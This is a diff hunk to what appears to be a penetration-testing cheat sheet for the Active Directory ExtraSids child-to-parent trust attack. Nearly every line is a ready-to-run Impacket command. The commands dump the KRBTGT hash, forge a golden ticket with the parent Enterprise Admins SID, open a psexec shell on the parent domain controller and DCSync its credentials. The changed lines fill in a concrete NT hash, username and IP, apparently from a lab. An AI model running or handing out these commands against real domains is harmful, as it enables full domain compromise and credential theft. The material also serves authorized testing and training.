@@ -225,9 +225,9 @@ LINUX EXTRASIDS WORKFLOW
 | **Dump Child KRBTGT** | `impacket-secretsdump domain/user@IP -just-dc-user domain/krbtgt` |
 | **Get Child SID** | `impacket-lookupsid domain/user@IP \| grep "Domain SID"` |
 | **Get Parent EA SID** | `impacket-lookupsid domain/user@Parent_IP \| grep -B12 "Enterprise Admins"` |
-| **Forge ExtraSids Ticket** | `impacket-ticketer -nthash <hash> -domain <child> -domain-sid <child_sid> -extra-sid <parent_ea_sid> <username>` |
-| **Set Ticket Env Var** | `export KRB5CCNAME=<username>.ccache` |
-| **Access Parent DC** | `impacket-psexec domain/user@parent_dc -k -no-pass -target-ip <IP>` |
+| **Forge ExtraSids Ticket** | `impacket-ticketer -nthash 2b576acbe6bcfda7294d6bd18041b8fe -domain <child> -domain-sid <child_sid> -extra-sid <parent_ea_sid> forend` |
+| **Set Ticket Env Var** | `export KRB5CCNAME=forend.ccache` |
+| **Access Parent DC** | `impacket-psexec domain/user@parent_dc -k -no-pass -target-ip 172.16.5.25` |
 | **Automated Attack** | `impacket-raiseChild -target-exec <parent_ip> child.domain/user` |
 | **DCSync Parent** | `impacket-secretsdump parent.domain/admin@parent_ip -hashes <lm>:<nt>` |
 
